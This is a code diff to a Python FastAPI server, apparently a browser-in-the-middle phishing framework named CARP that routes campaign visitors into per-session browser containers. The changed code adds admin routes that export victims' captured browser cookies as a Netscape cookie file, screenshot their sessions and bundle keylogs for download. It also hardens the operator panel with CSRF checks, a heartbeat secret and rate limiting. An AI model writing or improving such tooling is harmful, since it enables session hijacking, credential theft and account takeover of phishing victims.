+  <thead><tr><th>Domain</th><th>Name</th><th>Value</th><th>Path</th><th>Secure</th><th>HttpOnly</th></tr></thead>
+  <tbody>{rows_html if rows_html else "<tr><td colspan='6' style='color:#8b949e;text-align:center;padding:24px'>No cookies stored yet</td></tr>"}</tbody>
+</table>"""
+    return HTMLResponse(_layout("Cookies", "sessions", body))
+
+
+@app.get("/admin/cookies/{session}/export")
+async def admin_cookies_export(request: Request, session: str):
+    if not _is_admin(request):
+        return Response(status_code=403)
+    auth_resp = _check_admin_auth(request)
+    if auth_resp:
+        return auth_resp
+    if not re.match(r"^[A-Za-z0-9_-]+$", session):
+        return Response(status_code=400)
+
+    path = _session_data_path(session, "cookies.sqlite")
+    if not path:
+        return Response("No cookies captured yet.", status_code=404)
+
+    lines = ["# Netscape HTTP Cookie File", "# Extracted by CARP", ""]
+    try:
+        conn = sqlite3.connect(f"file:{path}?mode=ro", uri=True)
+        for host, name, value, cpath, expiry, secure in conn.execute(
+            "SELECT host, name, value, path, expiry, isSecure FROM moz_cookies ORDER BY host, name"
+        ):
+            flag = "TRUE" if str(host).startswith(".") else "FALSE"
+            sec = "TRUE" if secure else "FALSE"
+            lines.append(f"{host}\t{flag}\t{cpath}\t{sec}\t{expiry}\t{name}\t{value}")
+        conn.close()
+    except Exception:
+        return Response("Failed to read cookies.", status_code=500)
+
+    db.append_audit(f"export cookies session={session} by={_get_operator(request)}")
+    return PlainTextResponse(
+        "\n".join(lines),
+        headers={"Content-Disposition": f"attachment; filename=cookies_{session[:12]}.txt"},
+    )
+
+
+@app.get("/admin/screenshot/{session}")
+async def admin_screenshot(request: Request, session: str):
+    if not _is_admin(request):
+        return Response(status_code=403)
+    auth_resp = _check_admin_auth(request)
+    if auth_resp:
+        return auth_resp
+    if not re.match(r"^[A-Za-z0-9_-]+$", session):
+        return Response(status_code=400)
+
+    await asyncio.to_thread(take_screenshot, session)
+    path = _session_data_path(session, "screenshot.png")
+    if not path:
+        return Response("Screenshot not available. Container may not be running.", status_code=404)
+    try:
+        with open(path, "rb") as f:
+            data = f.read()
+    except OSError:
+        return Response("Failed to read screenshot.", status_code=500)
+    return Response(content=data, media_type="image/png")
+
+
+@app.post("/admin/kill/{session}")
+async def admin_kill(request: Request, session: str, csrf: str = Form("", alias="_csrf")):
+    if not _is_admin(request):
+        return Response(status_code=403)
+    auth_resp = _check_admin_auth(request)
+    if auth_resp:
+        return auth_resp
+    if not _csrf_valid(csrf):
+        return Response("Invalid CSRF token", status_code=403)
     if kill_container(session):
-        _last_seen.pop(session, None)
-        append_audit(f"kill session={session}")
+        db.delete_last_seen(session)
+        db.append_audit(f"kill session={session} by={_get_operator(request)}")
         return RedirectResponse(url="/admin", status_code=303)
     return Response(content="Container not found", status_code=404)
 
@@ -1265,41 +1601,47 @@ async def admin_kill_selected(request: Request):
     if auth_resp:
         return auth_resp
     form = await request.form()
+    if not _csrf_valid(str(form.get("_csrf", ""))):
+        return Response("Invalid CSRF token", status_code=403)
     sessions = form.getlist("sessions")
     killed = 0
     for session in sessions:
         if re.match(r"^[A-Za-z0-9_-]+$", session):
             if kill_container(session):
-                _last_seen.pop(session, None)
+                db.delete_last_seen(session)
                 killed += 1
-    append_audit(f"kill-selected count={killed}")
+    db.append_audit(f"kill-selected count={killed} by={_get_operator(request)}")
     return RedirectResponse(f"/admin?msg=Killed+{killed}+session(s)&msg_type=success", status_code=303)
 
 
 @app.post("/admin/kill-all")
-async def admin_kill_all(request: Request):
+async def admin_kill_all(request: Request, csrf: str = Form("", alias="_csrf")):
     if not _is_admin(request):
         return Response(status_code=403)
     auth_resp = _check_admin_auth(request)
     if auth_resp:
         return auth_resp
+    if not _csrf_valid(csrf):
+        return Response("Invalid CSRF token", status_code=403)
     rows = list_user_containers()
     killed = 0
     for r in rows:
         if kill_container(r["session_id"]):
-            _last_seen.pop(r["session_id"], None)
+            db.delete_last_seen(r["session_id"])
             killed += 1
-    append_audit(f"kill-all count={killed}")
+    db.append_audit(f"kill-all count={killed} by={_get_operator(request)}")
     return RedirectResponse(f"/admin?msg=Killed+{killed}+session(s)&msg_type=success", status_code=303)
 
 
 @app.post("/admin/kill-idle")
-async def admin_kill_idle(request: Request):
+async def admin_kill_idle(request: Request, csrf: str = Form("", alias="_csrf")):
     if not _is_admin(request):
         return Response(status_code=403)
     auth_resp = _check_admin_auth(request)
     if auth_resp:
         return auth_resp
+    if not _csrf_valid(csrf):
+        return Response("Invalid CSRF token", status_code=403)
     settings = load_settings()
     threshold = settings["idle_timeout_minutes"] * 60
     now = time.time()
@@ -1309,9 +1651,9 @@ async def admin_kill_idle(request: Request):
         last_ts = r.get("last_seen_ts") or r["created_ts"]
         if (now - last_ts) > threshold:
             if kill_container(sid):
-                _last_seen.pop(sid, None)
+                db.delete_last_seen(sid)
                 killed += 1
-    append_audit(f"kill-idle count={killed} threshold_min={settings['idle_timeout_minutes']}")
+    db.append_audit(f"kill-idle count={killed} threshold_min={settings['idle_timeout_minutes']} by={_get_operator(request)}")
     return RedirectResponse(f"/admin?msg=Killed+{killed}+idle+session(s)&msg_type=success", status_code=303)
 
 
@@ -1323,20 +1665,35 @@ async def admin_export_keylogs(request: Request):
     if auth_resp:
         return auth_resp
 
-    buf = io.BytesIO()
-    with zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zf:
+    tmp = tempfile.SpooledTemporaryFile(max_size=5 * 1024 * 1024)
+    with zipfile.ZipFile(tmp, "w", zipfile.ZIP_DEFLATED) as zf:
         try:
-            for fname in os.listdir(KEYLOGS_MOUNT_DEST):
-                if fname.endswith(".txt"):
-                    fpath = os.path.join(KEYLOGS_MOUNT_DEST, fname)
-                    if os.path.isfile(fpath):
-                        zf.write(fpath, fname)
+            for entry in os.listdir(KEYLOGS_MOUNT_DEST):
+                entry_path = os.path.join(KEYLOGS_MOUNT_DEST, entry)
+                if os.path.isdir(entry_path):
+                    for fname in os.listdir(entry_path):
+                        fpath = os.path.join(entry_path, fname)
+                        if os.path.isfile(fpath):
+                            zf.write(fpath, f"{entry}/{fname}")
+                elif entry.endswith(".txt") and os.path.isfile(entry_path):
+                    zf.write(entry_path, entry)
         except OSError:
             pass
-    buf.seek(0)
-    append_audit("export keylogs zip")
+    tmp.seek(0)
+
+    async def _stream_zip():
+        try:
+            while True:
+                chunk = tmp.read(65536)
+                if not chunk:
+                    break
+                yield chunk
+        finally:
+            tmp.close()
+
+    db.append_audit(f"export keylogs zip by={_get_operator(request)}")
     return StreamingResponse(
-        buf,
+        _stream_zip(),
         media_type="application/zip",
         headers={"Content-Disposition": "attachment; filename=keylogs.zip"},
     )
@@ -1346,13 +1703,16 @@ async def admin_export_keylogs(request: Request):
 # Heartbeat — called by user containers every ~30s
 # ---------------------------------------------------------------------------
 @app.post("/heartbeat")
-async def heartbeat(request: Request, session: str = ""):
-    # Accept on any port; validate session id
+async def heartbeat(request: Request, session: str = "", secret: str = ""):
     if not session:
         session = request.query_params.get("session", "")
+    if not secret:
+        secret = request.query_params.get("secret", "")
+    if not _heartbeat_secret or not hmac.compare_digest(secret, _heartbeat_secret):
+        return Response(status_code=403)
     if not re.match(r"^[A-Za-z0-9_-]+$", session):
         return Response(status_code=400)
-    _last_seen[session] = time.time()
+    db.set_last_seen(session, time.time())
     return Response(status_code=204)
 
 
@@ -1384,10 +1744,11 @@ def _loading_page(url: str, campaign: Optional[dict] = None) -> Response:
 
 def _cookie_then_redirect(session: str, url: str, port: int = 80) -> Response:
     safe_url = html_escape(url, quote=True)
+    js_url = json.dumps(url)
     html = (
         f"<!DOCTYPE html><html><head>"
         f'<meta http-equiv="refresh" content="0;url={safe_url}"/>'
-        f"<script>window.location.href={repr(url)};</script>"
+        f"<script>window.location.href={js_url};</script>"
         f"</head><body>Redirecting…</body></html>"
     )
     response = Response(content=html, status_code=200, media_type="text/html")
@@ -1409,12 +1770,11 @@ async def bootstrap_or_fallback(request: Request, full_path: str):
     # Resolve campaign from incoming port (set by Traefik X-Forwarded-Port)
     port = get_forwarded_port(request)
     campaign = get_campaign_for_port(port)
-
-    # Existing session? Look for the per-port cookie (session_<port>=<id>)
     cookie_header = request.headers.get("cookie")
-    session = get_session_from_cookie(cookie_header, port)
 
-    if session and await container_exists_for_session_retry(session):
+    # Existing session cookie? Route to that container.
+    session = get_session_from_cookie(cookie_header, port)
+    if session and await asyncio.to_thread(container_exists_for_session, session):
         url = str(request.url.replace(path=request.scope.get("root_path", "") or "/"))
         return _cookie_then_redirect(session, url, port)
 
@@ -1426,17 +1786,36 @@ async def bootstrap_or_fallback(request: Request, full_path: str):
         from fastapi.responses import JSONResponse
         return JSONResponse(content={}, status_code=404)
 
-    # Pending session for this port?
-    now = time.time()
-    if port in _pending_sessions and (now - _pending_ts.get(port, 0)) < PENDING_SESSION_TTL:
-        session = _pending_sessions[port]
-        url = str(request.url.replace(path=request.scope.get("root_path", "") or "/"))
-        return _cookie_then_redirect(session, url, port)
-
+    _prune_expired_pending()
     url = str(request.url.replace(path=request.scope.get("root_path", "") or "/"))
-    if port in _creating_ports:
-        return _loading_page(url, campaign)
 
-    _creating_ports.add(port)
-    asyncio.create_task(_create_container_background(port, campaign))
-    return _loading_page(url, campaign)
+    # Check for a provisional token from a previous request by THIS visitor
+    prov_token = _get_provisional_token(cookie_header)
+
+    if prov_token:
+        pending_sid, pending_status = db.get_pending(prov_token)
+        if pending_status == "ready" and pending_sid:
+            # Container is ready — promote to real session cookie
+            db.delete_pending(prov_token)
+            response = _cookie_then_redirect(pending_sid, url, port)
+            response.delete_cookie(key=PROVISIONAL_COOKIE, path="/")
+            return response
+        if pending_status == "creating":
+            # Still being created — show loading page (keep provisional cookie)
+            return _loading_page(url, campaign)
+
+    # Per-IP rate limit on new container creation
+    client_ip = request.headers.get("x-forwarded-for", "").split(",")[0].strip() or (request.client.host if request.client else "unknown")
+    if not _check_bootstrap_rate(client_ip):
+        return Response("Rate limited", status_code=429)
+
+    # New visitor: issue a provisional token and start container creation
+    prov_token = secrets.token_urlsafe(16)
+    db.insert_pending_creating(prov_token)
+    asyncio.create_task(_create_container_background(prov_token, campaign))
+    response = _loading_page(url, campaign)
+    response.set_cookie(
+        key=PROVISIONAL_COOKIE, value=prov_token, path="/",
+        httponly=True, max_age=120, samesite="lax",
+    )
+    return response
